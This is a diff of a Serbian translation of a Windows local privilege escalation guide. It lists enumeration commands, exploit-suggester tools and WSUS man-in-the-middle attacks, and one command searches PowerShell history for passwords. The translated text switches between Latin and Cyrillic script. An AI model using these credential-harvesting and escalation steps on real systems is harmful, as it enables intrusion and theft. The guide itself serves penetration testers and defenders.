@@ -1,27 +1,27 @@
-# <span class="translation-source-anchor" id="lokalno-podizanje-privilegija-u-windows-u"></span><span class="translation-source-anchor" id="windows-local-privilege-escalation"></span>Lokalna eskalacija privilegija u Windows-u
+# <span class="translation-source-anchor" id="windows-local-privilege-escalation"></span>Podizanje lokalnih privilegija u Windowsu
 
 {{#include ../../banners/hacktricks-training.md}}
 
-### <span class="translation-source-anchor" id="najbolji-alat-za-pronalaženje-vektora-za-lokalno-podizanje-privilegija-u-windows-u-winpeas"></span><span class="translation-source-anchor" id="best-tool-to-look-for-windows-local-privilege-escalation-vectors-winpeas"></span>**Najbolji alat za pronalaženje vektora lokalne eskalacije privilegija u Windows-u:** [**WinPEAS**](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite/tree/master/winPEAS)
+### <span class="translation-source-anchor" id="best-tool-to-look-for-windows-local-privilege-escalation-vectors-winpeas"></span>**Najbolji alat za pronalaženje načina za lokalno podizanje privilegija u Windowsu:** [**WinPEAS**](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite/tree/master/winPEAS)
 
-Ova stranica objedinjuje opštu metodologiju za eskalaciju privilegija u Windows-u iz nekoliko temeljnih vodiča.<sup>[[1]](#references)[[3]](#references)[[6]](#references)[[7]](#references)[[8]](#references)[[11]](#references)</sup> Praktičan tok enumeracije oslanja se i na radionice i kontrolne liste zajednice.<sup>[[4]](#references)[[9]](#references)[[10]](#references)</sup> Materijal o ranijim napadima uključuje prezentaciju sa konferencije DerbyCon o eskalaciji privilegija u Windows-u.<sup>[[5]](#references)</sup>
+Ova stranica objedinjuje opštu metodologiju za podizanje privilegija u Windowsu iz nekoliko temeljnih vodiča.<sup>[[1]](#references)[[3]](#references)[[6]](#references)[[7]](#references)[[8]](#references)[[11]](#references)</sup> Praktični tok enumeracije oslanja se i na radionice zajednice i kontrolne liste.<sup>[[4]](#references)[[9]](#references)[[10]](#references)</sup> Istorijski materijal o napadima obuhvata i DerbyCon prezentaciju o podizanju privilegija u Windowsu.<sup>[[5]](#references)</sup>
 
-Za sažet pregled koristite [kontrolnu listu za lokalnu eskalaciju privilegija](../checklist-windows-privilege-escalation.md).
+Za sažet pregled koristite [kontrolnu listu za lokalno podizanje privilegija](../checklist-windows-privilege-escalation.md).
 
-## <span class="translation-source-anchor" id="osnove-windows-a"></span><span class="translation-source-anchor" id="initial-windows-theory"></span>Osnovna teorija o Windows-u
+## <span class="translation-source-anchor" id="initial-windows-theory"></span>Osnove Windowsa
 
-### <span class="translation-source-anchor" id="tokeni-pristupa"></span><span class="translation-source-anchor" id="access-tokens"></span>Pristupni tokeni
+### <span class="translation-source-anchor" id="access-tokens"></span>Pristupni tokeni
 
-**Ako ne znate šta su pristupni tokeni u Windows-u, pročitajte sledeću stranicu pre nego što nastavite:**
+**Ako ne znate šta su pristupni tokeni u Windowsu, pročitajte sledeću stranicu pre nego što nastavite:**
 
 
 {{#ref}}
 access-tokens.md
 {{#endref}}
 
-### <span class="translation-source-anchor" id="acls---daclssaclsaces"></span>ACL-ovi - DACL-ovi/SACL-ovi/ACE-ovi
+### <span class="translation-source-anchor" id="acls---daclssaclsaces"></span>ACL-ovi – DACL-ovi/SACL-ovi/ACE-ovi
 
-**Za više informacija o ACL-ovima - DACL-ovima/SACL-ovima/ACE-ovima pogledajte sledeću stranicu:**
+**Više informacija o ACL-ovima – DACL-ovima/SACL-ovima/ACE-ovima potražite na sledećoj stranici:**
 
 
 {{#ref}}
@@ -30,43 +30,43 @@ acls-dacls-sacls-aces.md
 
 ### <span class="translation-source-anchor" id="integrity-levels"></span>Nivoi integriteta
 
-**Ako ne znate šta su nivoi integriteta u Windows-u, pročitajte sledeću stranicu pre nego što nastavite:**
+**Ako ne znate šta su nivoi integriteta u Windowsu, pročitajte sledeću stranicu pre nego što nastavite:**
 
 
 {{#ref}}
 integrity-levels.md
 {{#endref}}
 
-## <span class="translation-source-anchor" id="windows-bezbednosne-kontrole"></span><span class="translation-source-anchor" id="windows-security-controls"></span>Bezbednosni mehanizmi Windows-a
+## <span class="translation-source-anchor" id="windows-security-controls"></span>Bezbednosne kontrole u Windowsu
 
-U Windows-u postoje različiti mehanizmi koji bi mogli da vas **spreče da izvršite enumeraciju sistema** ili pokrenete izvršne datoteke, ili čak da **otkriju vaše aktivnosti**. Trebalo bi da **pročitate** sledeću **stranicu** i **izvršite enumeraciju** svih ovih **odbrambenih** **mehanizama** pre nego što započnete enumeraciju radi eskalacije privilegija:
+U Windowsu postoje različiti mehanizmi koji mogu **da vas spreče da vršite enumeraciju sistema**, pokrećete izvršne datoteke ili čak **otkriju vaše aktivnosti**. Trebalo bi da **pročitate** sledeću **stranicu** i **izvršite enumeraciju** svih ovih **mehanizama** **odbrane** pre nego što započnete enumeraciju za podizanje privilegija:
 
 
 {{#ref}}
 ../authentication-credentials-uac-and-efs/
 {{#endref}}
 
-Fizički pristup takođe može da pretvori izmenu UEFI NVRAM-a van pokrenutog sistema u DMA pristup pre pokretanja i lanac za izmenu Windows `SYSTEM` memorije:
+Fizički pristup može da omogući i da se izmena UEFI NVRAM-a van mreže pretvori u DMA napad pre pokretanja sistema i lanac izmena memorije Windows `SYSTEM` procesa:
 
 {{#ref}}
 ../../hardware-physical-access/firmware-analysis/uefi-ifr-nvram-security-setting-patching.md
 {{#endref}}
 
-### <span class="translation-source-anchor" id="zaštita-administratora--tiho-podizanje-privilegija-uiaccess-a"></span><span class="translation-source-anchor" id="admin-protection--uiaccess-silent-elevation"></span>Zaštita administratora / tiho podizanje privilegija pomoću UIAccess-a
+### <span class="translation-source-anchor" id="admin-protection--uiaccess-silent-elevation"></span>Admin Protection / tiho podizanje privilegija putem UIAccess-a
 
-Procesi sa UIAccess-om pokrenuti preko `RAiLaunchAdminProcess` mogu se zloupotrebiti za dostizanje visokog nivoa integriteta bez upita kada se zaobiđu AppInfo provere bezbednih putanja. Pogledajte ovde namenski postupak za zaobilaženje zaštite administratora pomoću UIAccess-a:
+Procesi UIAccess pokrenuti putem `RAiLaunchAdminProcess` mogu se zloupotrebiti za dostizanje nivoa High IL bez upita, kada se zaobiđu AppInfo provere bezbedne putanje. Ovde pogledajte namenski postupak za zaobilaženje UIAccess/Admin Protection:
 
 {{#ref}}
 uiaccess-admin-protection-bypass.md
 {{#endref}}
 
-Prosleđivanje podešavanja registra za funkcije pristupačnosti na bezbednoj radnoj površini može se zloupotrebiti za proizvoljan upis u registar sa privilegijama naloga SYSTEM (RegPwn):<sup>[[18]](#references)</sup>
+Propagacija preko registra za pristupačnost Secure Desktop-a može se zloupotrebiti za proizvoljan upis u registar kao SYSTEM (RegPwn):<sup>[[18]](#references)</sup>
 
 {{#ref}}
 secure-desktop-accessibility-registry-propagation-regpwn.md
 {{#endref}}
 
-Novije verzije Windows-a uvele su i putanju za lokalnu eskalaciju privilegija putem **SMB-a na proizvoljnom portu**, pri kojoj se privilegovana lokalna NTLM autentifikacija prosleđuje nazad preko ponovo upotrebljene SMB TCP veze:
+Novije verzije Windowsa uvele su i **SMB putanju za proizvoljan port** za lokalno podizanje privilegija, gde se privilegovana lokalna NTLM autentifikacija odražava preko ponovo upotrebljene SMB TCP veze:
 
 {{#ref}}
 local-ntlm-reflection-via-smb-arbitrary-port.md
@@ -74,11 +74,11 @@ local-ntlm-reflection-via-smb-arbitrary-port.md
 
 ## <span class="translation-source-anchor" id="system-info"></span>Informacije o sistemu
 
-Za lokalni pregled iz postojeće PowerShell sesije pogledajte [Enumeraciju Windows-a pomoću .NET-a](../basic-powershell-for-pentesters/dotnet-enumeration.md). Ovi primeri dopunjuju provere u nastavku bez pokretanja zasebnih izvršnih datoteka za enumeraciju.
+Za popis lokalnog sistema iz postojeće PowerShell sesije pogledajte [Enumeracija Windowsa pomoću .NET-a](../basic-powershell-for-pentesters/dotnet-enumeration.md). Ovi primeri dopunjuju provere u nastavku, bez pokretanja zasebnih izvršnih programa za enumeraciju.
 
 ### <span class="translation-source-anchor" id="version-info-enumeration"></span>Enumeracija informacija o verziji
 
-Proverite da li verzija Windows-a ima neku poznatu ranjivost (proverite i primenjene zakrpe).
+Proverite da li postoje poznate ranjivosti u verziji Windowsa (proverite i primenjene zakrpe).
 
 ```bash
 systeminfo
@@ -93,36 +93,36 @@ Get-WmiObject -query 'select * from win32_quickfixengineering' | foreach {$_.hot
 Get-Hotfix -description "Security update" #List only "Security Update" patches
 ```
 
-### <span class="translation-source-anchor" id="eksploiti-za-određene-verzije"></span><span class="translation-source-anchor" id="version-exploits"></span>Eksploatacije specifične za verziju
+### <span class="translation-source-anchor" id="version-exploits"></span>Експлоатације по верзијама
 
-Ovaj [sajt](https://msrc.microsoft.com/update-guide/vulnerability) koristan je za pronalaženje detaljnih informacija o Microsoft bezbednosnim ranjivostima. Baza sadrži više od 4.700 bezbednosnih ranjivosti, što pokazuje **ogromnu površinu napada** koju predstavlja Windows okruženje.
+Овај [сајт](https://msrc.microsoft.com/update-guide/vulnerability) је користан за претраживање детаљних информација о безбедносним рањивостима компаније Microsoft. Ова база података садржи више од 4.700 безбедносних рањивости, што показује **огромну површину за нападе** коју представља Windows окружење.
 
-**Na sistemu**
+**На систему**
 
 - _post/windows/gather/enum_patches_
 - _post/multi/recon/local_exploit_suggester_
 - [_watson_](https://github.com/rasta-mouse/Watson)
-- [_winpeas_](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite) _(Winpeas ima ugrađen watson)_
-- [_winpeas_](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite) — popisuje verziju OS-a, instalirana ažuriranja i odabrane potencijalno relevantne bezbednosne izveštaje; proverite tačan proizvod i ažuriranja koja zamenjuju prethodna pre nego što rezultat smatrate primenljivim.
+- [_winpeas_](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite) _(Winpeas има уграђен watson)_
+- [_winpeas_](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite) — пописује верзију оперативног система, инсталиране исправке и могуће кандидате из одговарајућих безбедносних упозорења; проверите тачан производ и накнадне исправке пре него што закључите да се резултат односи на ваш систем.
 
-Za lokalni exploit specifičan za određenu verziju proverite **arhitekturu pokrenutog procesa**, kao i arhitekturu OS-a. Na 64-bitnom Windows-u, 32-bitni proces podleže [WOW64 preusmeravanju sistema datoteka](https://learn.microsoft.com/en-us/windows/win32/winprog64/file-system-redirector): `%windir%\System32` se obično razrešava u 32-bitni sistemski direktorijum, dok `%windir%\Sysnative` tom procesu omogućava pristup izvornom sistemskom direktorijumu. Taj alias nije dostupan 64-bitnom procesu. Verzija OS-a ili kandidat zasnovan na nedostajućem KB-u ne dokazuju da je iskorišćavanje moguće; uporedite pokrenutu verziju, instalirano ažuriranje ili ažuriranje koje ga zamenjuje, arhitekturu procesa i preduslove za exploit sa [Microsoft bezbednosnim biltenom](https://learn.microsoft.com/en-us/security-updates/securitybulletins/2016/ms16-032) za konkretan problem.
+За локалну експлоатацију специфичну за одређену верзију, проверите **архитектуру покренутог процеса** , као и архитектуру оперативног система. На 64-битном систему Windows, 32-битни процес подлеже [WOW64 преусмеравању система датотека](https://learn.microsoft.com/en-us/windows/win32/winprog64/file-system-redirector): `%windir%\System32` се обично разрешава на 32-битни системски директоријум, док `%windir%\Sysnative` том процесу омогућава приступ изворном системском директоријуму. Овај псеудоним није доступан 64-битном процесу. Издање ОС-а или кандидат за недостајућу KB исправку не доказује да је систем рањив; упоредите верзију система која је тренутно покренута, инсталирану или накнадну исправку, архитектуру процеса, и предуслове за експлоатацију са [Microsoft безбедносним билтеном](https://learn.microsoft.com/en-us/security-updates/securitybulletins/2016/ms16-032) за конкретан проблем.
 
-Za primer oštećenja memorije servisa pogledajte [pomeraje prstenastog bafera deljene memorije za MIDI kojima upravlja klijent](../../binary-exploitation/array-indexing.md#client-controlled-shared-memory-ring-positions). Objavljeni pomeraji steka važe samo za testiranu verziju; dostizanje `LOCAL SERVICE` razlikuje se od kasnijeg koraka [SeImpersonate/EfsPotato](roguepotato-and-printspoofer.md) kojim se dolazi do `SYSTEM`.<sup>[[44]](#references)</sup>
+За пример оштећења меморије сервиса погледајте [помераје у прстену дељене меморије за MIDI којима управља клијент](../../binary-exploitation/array-indexing.md#client-controlled-shared-memory-ring-positions). Објављени помераји стека важе само за тестирано издање; добијање приступа као `LOCAL SERVICE` разликује се од каснијег корака [SeImpersonate/EfsPotato](roguepotato-and-printspoofer.md) за прелазак на `SYSTEM`.<sup>[[44]](#references)</sup>
 
-**Lokalno, uz informacije o sistemu**
+**Локално, уз информације о систему**
 
 - [https://github.com/AonCyberLabs/Windows-Exploit-Suggester](https://github.com/AonCyberLabs/Windows-Exploit-Suggester)
 - [https://github.com/bitsadmin/wesng](https://github.com/bitsadmin/wesng)
 
-**GitHub repozitorijumi sa exploitima:**
+**GitHub репозиторијуми експлоатација:**
 
 - [https://github.com/nomi-sec/PoC-in-GitHub](https://github.com/nomi-sec/PoC-in-GitHub)
 - [https://github.com/abatchy17/WindowsExploits](https://github.com/abatchy17/WindowsExploits)
 - [https://github.com/SecWiki/windows-kernel-exploits](https://github.com/SecWiki/windows-kernel-exploits)
 
-### <span class="translation-source-anchor" id="environment"></span>Okruženje
+### <span class="translation-source-anchor" id="environment"></span>Окружење
 
-Da li su neki akreditivi ili korisne informacije sačuvani u promenljivama okruženja?
+Да ли су неки акредитиви или корисни подаци сачувани у променљивим окружења?
 
 ```bash
 set
@@ -130,7 +130,7 @@ dir env:
 Get-ChildItem Env: | ft Key,Value -AutoSize
 ```
 
-### <span class="translation-source-anchor" id="powershell-history"></span>Istorija PowerShell-a
+### <span class="translation-source-anchor" id="powershell-history"></span>PowerShell историја
 
 ```bash
 ConsoleHost_history #Find the PATH where is saved
@@ -142,11 +142,11 @@ cat (Get-PSReadlineOption).HistorySavePath
 cat (Get-PSReadlineOption).HistorySavePath | sls passw
 ```
 
-Ako je [PowerShell profil](../basic-powershell-for-pentesters/#powershell-profile-startup-injection) dostupan za pisanje, to je zasebna mogućnost za izvršavanje pri pokretanju; proverite da li korisnik s višim privilegijama zaista učitava taj profil pre nego što to smatrate eskalacijom privilegija.
+[Профил PowerShell-а у који може да се уписује](../basic-powershell-for-pentesters/#powershell-profile-startup-injection) представља засебан траг за извршавање при покретању; проверите да ли корисник са већим привилегијама заиста учитава тај профил пре него што га сматрате путем за ескалацију.
 
-### <span class="translation-source-anchor" id="powershell-transcript-datoteke"></span><span class="translation-source-anchor" id="powershell-transcript-files"></span>Datoteke PowerShell transkripata
+### <span class="translation-source-anchor" id="powershell-transcript-files"></span>Датотеке транскрипта PowerShell-а
 
-Kako da uključite ovu funkciju možete saznati na [https://sid-500.com/2017/11/07/powershell-enabling-transcription-logging-by-using-group-policy/](https://sid-500.com/2017/11/07/powershell-enabling-transcription-logging-by-using-group-policy/)
+Како да ово укључите можете сазнати у [https://sid-500.com/2017/11/07/powershell-enabling-transcription-logging-by-using-group-policy/](https://sid-500.com/2017/11/07/powershell-enabling-transcription-logging-by-using-group-policy/)
 
 ```bash
 #Check is enable in the registry
@@ -161,13 +161,13 @@ Start-Transcript -Path "C:\transcripts\transcript0.txt" -NoClobber
 Stop-Transcript
 ```
 
-`C:\Transcripts` je samo primer. [Politika PowerShell transkripcije](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.core/about/about_group_policy_settings#turn-on-powershell-transcription) obično upisuje datoteke u fasciklu Documents svakog korisnika, ali podešavanje `OutputDirectory` ili `Start-Transcript -OutputDirectory` može da preusmeri datoteke u deljenu ili skrivenu fasciklu. Proverite efektivnu putanju za izlazne datoteke i ACL datoteke pre nego što pregledate transkript: on može da sadrži argumente komandi i izlazne podatke, uključujući akreditive. Čitljiv transkript predstavlja trag samo ako njegov sadržaj otkriva upotrebljiv identitet s višim privilegijama i ako taj identitet može da se prijavi u odgovarajućem kontekstu.
+`C:\Transcripts` је само пример. [Смернице за транскрипцију PowerShell-а](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.core/about/about_group_policy_settings#turn-on-powershell-transcription) обично чувају датотеке у фасцикли Documents сваког корисника, али поставка `OutputDirectory` или `Start-Transcript -OutputDirectory` може да преусмери датотеке у дељену или скривену фасциклу. Пре него што прегледате транскрипт, проверите ефективну путању за излаз и ACL датотеке: транскрипт може да садржи аргументе команди и њихов излаз, укључујући акредитиве. Čitljiv transkript predstavlja trag samo ako njegov sadržaj otkriva upotrebljiv identitet sa višim privilegijama i ako taj identitet može da se prijavi u relevantnom kontekstu.
 
-### <span class="translation-source-anchor" id="evidentiranje-modula-u-powershell-u"></span><span class="translation-source-anchor" id="powershell-module-logging"></span>Evidentiranje PowerShell modula
+### <span class="translation-source-anchor" id="powershell-module-logging"></span>Evidentiranje PowerShell modula
 
-Beleže se detalji izvršavanja PowerShell pipeline-a, uključujući izvršene komande, pozive komandi i delove skripti. Međutim, potpuni detalji izvršavanja i izlazni rezultati možda neće biti zabeleženi.
+Beleže se detalji izvršavanja PowerShell pipeline-ova, uključujući izvršene komande, pozive komandi i delove skripti. Međutim, možda neće biti zabeleženi svi detalji izvršavanja niti rezultati.
 
-Da biste ovo omogućili, pratite uputstva u odeljku „Datoteke transkripta“ u dokumentaciji, birajući **„Module Logging“** umesto **„Powershell Transcription“**.
+Da biste ovo omogućili, pratite uputstva u odeljku „Datoteke transkripta“ u dokumentaciji i izaberite **„Evidentiranje modula“** umesto **„PowerShell transkripcija“**.
 
 ```bash
 reg query HKCU\Software\Policies\Microsoft\Windows\PowerShell\ModuleLogging
@@ -176,15 +176,15 @@ reg query HKCU\Wow6432Node\Software\Policies\Microsoft\Windows\PowerShell\Module
 reg query HKLM\Wow6432Node\Software\Policies\Microsoft\Windows\PowerShell\ModuleLogging
 ```
 
-Da biste videli poslednjih 15 događaja iz PowersShell logova, možete izvršiti:
+Poslednjih 15 događaja iz PowerShell evidencija možete prikazati izvršavanjem:
 
 ```bash
 Get-WinEvent -LogName "windows Powershell" | select -First 15 | Out-GridView
 ```
 
-### <span class="translation-source-anchor" id="powershell-script-block-logging"></span>PowerShell **beleženje blokova skripte**
+### <span class="translation-source-anchor" id="powershell-script-block-logging"></span>PowerShell **evidentiranje blokova skripti**
 
-Beleži se potpuna evidencija aktivnosti i celokupnog sadržaja izvršavanja skripte, čime se obezbeđuje da svaki blok koda bude dokumentovan dok se izvršava. Ovaj proces čuva sveobuhvatan revizorski trag svake aktivnosti, koristan za forenzičku analizu i analizu zlonamernog ponašanja. Dokumentovanje svih aktivnosti u trenutku izvršavanja pruža detaljan uvid u proces.
+Beleži se potpuna aktivnost i celokupan sadržaj izvršavanja skripte, čime se osigurava dokumentovanje svakog bloka koda tokom izvršavanja. Ovim postupkom čuva se sveobuhvatan revizijski trag svake aktivnosti, koristan za forenzičku analizu i analizu zlonamernog ponašanja. Detaljnim beleženjem svih aktivnosti u trenutku izvršavanja pruža se uvid u proces.
 
 ```bash
 reg query HKCU\Software\Policies\Microsoft\Windows\PowerShell\ScriptBlockLogging
@@ -193,8 +193,8 @@ reg query HKCU\Wow6432Node\Software\Policies\Microsoft\Windows\PowerShell\Script
 reg query HKLM\Wow6432Node\Software\Policies\Microsoft\Windows\PowerShell\ScriptBlockLogging
 ```
 
-Događaji evidentiranja za blok skripte nalaze se u Windows Event Viewer-u na putanji: **Dnevnici aplikacija i usluga > Microsoft > Windows > PowerShell > Operativni**.\
-Da biste videli poslednjih 20 događaja, možete koristiti:
+Događaji evidentiranja blokova skripti nalaze se u Windows Event Viewer-u na putanji: **Evidencije aplikacija i usluga > Microsoft > Windows > PowerShell > Operativno**.\
+Poslednjih 20 događaja možete prikazati pomoću:
 
 ```bash
 Get-WinEvent -LogName "Microsoft-Windows-Powershell/Operational" | select -first 20 | Out-Gridview
@@ -207,7 +207,7 @@ reg query "HKCU\Software\Microsoft\Windows\CurrentVersion\Internet Settings"
 reg query "HKLM\Software\Microsoft\Windows\CurrentVersion\Internet Settings"
 ```
 
-### <span class="translation-source-anchor" id="diskovi"></span><span class="translation-source-anchor" id="drives"></span>Disk jedinice
+### <span class="translation-source-anchor" id="drives"></span>Disk jedinice
 
 ```bash
 wmic logicaldisk get caption || fsutil fsinfo drives
@@ -217,13 +217,13 @@ Get-PSDrive | where {$_.Provider -like "Microsoft.PowerShell.Core\FileSystem"}| 
 
 ## WSUS
 
-Ranije smernice su sažele rizik na sledeći način:
+Ranije smernice sažele su rizik na sledeći način:
 
-Možete kompromitovati sistem ako se ažuriranja ne zahtevaju preko http**S**, već preko http.
+Sistem može biti kompromitovan ako se ažuriranja ne preuzimaju preko http**S** , već preko http.
 
-HTTP WSUS krajnja tačka predstavlja razlog za proveru mogućnosti presretanja metapodataka ažuriranja. Iskorišćavanje zavisi i od toga da li klijent koristi taj WSUS server, da li napadač može da presretne ili kontroliše njegov saobraćaj, kao i od klijentove politike poverenja u ažuriranja i njihove instalacije. Sam URL ne dokazuje mogućnost izvršavanja koda. [Microsoft preporučuje TLS za WSUS metapodatke](https://learn.microsoft.com/en-us/windows-server/administration/windows-server-update-services/deploy/2-configure-wsus).
+WSUS krajnja tačka koja koristi HTTP predstavlja trag za proveru mogućeg presretanja metapodataka ažuriranja. Eksploatacija takođe zavisi od toga da li klijent koristi taj WSUS server, da li napadač može da presretne ili kontroliše njegov saobraćaj i od pravila klijenta za poverenje u ažuriranja i njihovu instalaciju. Sama URL adresa ne dokazuje izvršavanje koda. [Microsoft preporučuje TLS za WSUS metapodatke](https://learn.microsoft.com/en-us/windows-server/administration/windows-server-update-services/deploy/2-configure-wsus).
 
-Počnite tako što ćete proveriti da li mreža koristi WSUS ažuriranja bez SSL-a, pokretanjem sledećeg u cmd-u:
+Najpre proverite da li mreža koristi WSUS ažuriranja bez SSL-a tako što ćete izvršiti sledeće u cmd-u:
 
 ```
 reg query HKLM\Software\Policies\Microsoft\Windows\WindowsUpdate /v WUServer
@@ -235,7 +235,7 @@ Ili sledeće u PowerShell-u:
 Get-ItemProperty -Path HKLM:\Software\Policies\Microsoft\Windows\WindowsUpdate -Name "WUServer"
 ```
 
-Ako dobijete odgovor poput nekog od ovih:
+Ako dobijete neki od sledećih odgovora:
 
 ```bash
 HKEY_LOCAL_MACHINE\Software\Policies\Microsoft\Windows\WindowsUpdate
@@ -250,17 +250,17 @@ PSDrive      : HKLM
 PSProvider   : Microsoft.PowerShell.Core\Registry
 ```
 
-A ako je `HKLM\Software\Policies\Microsoft\Windows\WindowsUpdate\AU /v UseWUServer` ili `Get-ItemProperty -Path hklm:\software\policies\microsoft\windows\windowsupdate\au -name "usewuserver"` jednako `1`.
+I ako je `HKLM\Software\Policies\Microsoft\Windows\WindowsUpdate\AU /v UseWUServer` ili `Get-ItemProperty -Path hklm:\software\policies\microsoft\windows\windowsupdate\au -name "usewuserver"` jednako `1`.
 
-Prvobitna tvrdnja o uslovima primenljivosti glasila je:
+Prvobitna izjava o primenljivosti glasila je:
 
-Tada **se ranjivost može iskoristiti.** Ako je poslednja vrednost u registru jednaka 0, WSUS unos će biti zanemaren.
+Tada je **moguća eksploatacija.** Ako je poslednji registar jednak 0, WSUS unos će biti zanemaren.
 
-Kada je `UseWUServer` jednako `1`, Windows Update koristi konfigurisanu intranet uslugu. To potvrđuje preduslov za presretanje HTTP saobraćaja, ali ne dokazuje da su presretanje, prihvatanje zlonamernog ažuriranja ili instalacija sa povišenim privilegijama mogući. Kada je vrednost `0`, ta politika ne bira ovu konkretnu konfigurisanu WSUS krajnju tačku.
+Када је `UseWUServer` подешен на `1`, Windows Update користи конфигурисану интранет услугу. Ово потврђује предуслов за путању пресретања HTTP саобраћаја, али не доказује да је могуће пресретање, прихватање злонамерних ажурирања или инсталација са повишеним привилегијама. Када је подешен на `0`, та конкретна конфигурисана WSUS крајња тачка није изабрана том смерницом.
 
-Za iskorišćavanje ovih ranjivosti možete koristiti alate kao što su: [Wsuxploit](https://github.com/pimps/wsuxploit), [pyWSUS ](https://github.com/GoSecure/pywsus)- To su skripte za MiTM napade koje ubacuju „lažna“ ažuriranja u WSUS saobraćaj bez SSL-a.
+Да бисте искористили ове рањивости, можете користити алате као што су: [Wsuxploit](https://github.com/pimps/wsuxploit), [pyWSUS ](https://github.com/GoSecure/pywsus)— ово су наоружане MiTM скрипте за експлоатацију којима се „лажна“ ажурирања убацују у WSUS саобраћај који није заштићен SSL-ом.
 
-Pročitajte istraživanje ovde:
+Истраживање прочитајте овде:
 
 {{#file}}
 CTX_WSUSpect_White_Paper (1).pdf
@@ -268,28 +268,28 @@ CTX_WSUSpect_White_Paper (1).pdf
 
 **WSUS CVE-2020-1013**
 
-[**Pročitajte ceo izveštaj ovde**](https://www.gosecure.net/blog/2020/09/08/wsus-attacks-part-2-cve-2020-1013-a-windows-10-local-privilege-escalation-1-day/).<sup>[[33]](#references)</sup>\
-U osnovi, ovo je propust koji ta greška iskorišćava:
+[**Прочитајте цео извештај овде**](https://www.gosecure.net/blog/2020/09/08/wsus-attacks-part-2-cve-2020-1013-a-windows-10-local-privilege-escalation-1-day/).<sup>[[33]](#references)</sup>\
+Укратко, ова грешка искоришћава следећи пропуст:
 
-> Ako možemo da izmenimo podešavanja proksija za svog lokalnog korisnika, a Windows Updates koristi proksi konfigurisan u podešavanjima Internet Explorera, onda možemo da pokrenemo [PyWSUS](https://github.com/GoSecure/pywsus) lokalno, presretnemo sopstveni saobraćaj i izvršimo kod kao korisnik sa povišenim privilegijama na svom uređaju.
+> Ако можемо да изменимо прокси за локалног корисника, а Windows Updates користи прокси конфигурисан у поставкама Internet Explorer-а, онда можемо локално да покренемо [PyWSUS](https://github.com/GoSecure/pywsus), пресретнемо сопствени саобраћај и покренемо код са повишеним привилегијама на свом систему.
 >
-> Osim toga, pošto WSUS usluga koristi podešavanja trenutnog korisnika, koristiće i njegovo skladište sertifikata. Ako generišemo samopotpisani sertifikat za WSUS ime hosta i dodamo ga u skladište sertifikata trenutnog korisnika, moći ćemo da presretnemo i HTTP i HTTPS WSUS saobraćaj. WSUS ne koristi mehanizme nalik HSTS-u koji bi pri prvoj upotrebi proverili pouzdanost sertifikata. Ako korisnik smatra prikazani sertifikat pouzdanim i sertifikat ima odgovarajuće ime hosta, usluga će ga prihvatiti.
+> Поред тога, пошто WSUS услуга користи поставке тренутног корисника, користиће и његово складиште сертификата. Ако генеришемо самопотписани сертификат за име WSUS хоста и додамо га у складиште сертификата тренутног корисника, моћи ћемо да пресретнемо WSUS саобраћај и преко HTTP-а и преко HTTPS-а. WSUS не користи механизме налик HSTS-у за спровођење провере сертификата по принципу „веруј при првој употреби“. Ако корисник верује представљеном сертификату и он садржи исправно име хоста, услуга ће га прихватити.
 
-Ovu ranjivost možete iskoristiti pomoću alata [**WSUSpicious**](https://github.com/GoSecure/wsuspicious) (kada bude objavljen).
+Ову рањивост можете искористити алатом [**WSUSpicious**](https://github.com/GoSecure/wsuspicious) (када буде објављен).
 
-### <span class="translation-source-anchor" id="wsus-administrator-controlled-updates"></span>Ažuriranja pod kontrolom WSUS administratora
+### <span class="translation-source-anchor" id="wsus-administrator-controlled-updates"></span>Злоупотреба ажурирања којима управља WSUS администратор
 
-Postoji zaseban put kada trenutni identitet može da **objavljuje i odobrava** ažuriranja na WSUS serveru. Proverite efektivno članstvo u serverskoj grupi `WSUS Administrators` i sve delegirane WSUS dozvole, pa utvrdite koja bi grupa klijentskih računara primila odobreno ažuriranje. [Microsoft zahteva privilegije WSUS administratora za odobravanje ažuriranja](https://learn.microsoft.com/en-us/powershell/module/updateservices/approve-wsusupdate), a [dokumentuje odnos poverenja pri objavljivanju](https://learn.microsoft.com/en-us/previous-versions/windows/desktop/bb902479%28v%3Dvs.85%29): klijenti moraju da veruju sertifikatu za potpisivanje koji se koristi za lokalno objavljen sadržaj. Pre nego što ovo smatrate putem za eskalaciju privilegija, potvrdite da je predloženo ažuriranje potpisano i prihvaćeno, da je primenljivo na cilj i da se instalira u kontekstu sa višim privilegijama. Sama HTTP vrednost `WUServer` ili naziv grupe ne potvrđuju te uslove.
+Постоји и посебан пут ако тренутни идентитет може да **објављује и одобрава** ажурирања на WSUS серверу. Проверите ефективно чланство у групи `WSUS Administrators` на серверу и све делегиране WSUS дозволе, а затим утврдите која група клијентских рачунара би примила одобрено ажурирање. [Microsoft захтева привилегије администратора WSUS-а за одобравање ажурирања](https://learn.microsoft.com/en-us/powershell/module/updateservices/approve-wsusupdate), и [документује однос поверења при објављивању](https://learn.microsoft.com/en-us/previous-versions/windows/desktop/bb902479%28v%3Dvs.85%29): клијенти морају да верују сертификату за потписивање који се користи за локално објављени садржај. Пре него што ово сматрате путем за ескалацију привилегија, потврдите да је кандидат за ажурирање потписан и прихваћен, да је применљив на циљ и да је инсталиран у контексту са вишим привилегијама. Само HTTP вредност `WUServer` или назив групе не потврђују те услове.
 
-### <span class="translation-source-anchor" id="zloupotreba-prilagođenih-ažuriranja-susdb-nepotpisani-payload-i-preko-txtesd"></span><span class="translation-source-anchor" id="susdb-custom-update-abuse-unsigned-payloads-via-txtesd"></span>Zloupotreba prilagođenih ažuriranja u SUSDB-u: nepotpisani sadržaj preko `.txt`/`.esd`
+### <span class="translation-source-anchor" id="susdb-custom-update-abuse-unsigned-payloads-via-txtesd"></span>Злоупотреба прилагођених ажурирања у SUSDB-у: непотписани корисни садржаји преко `.txt`/`.esd`
 
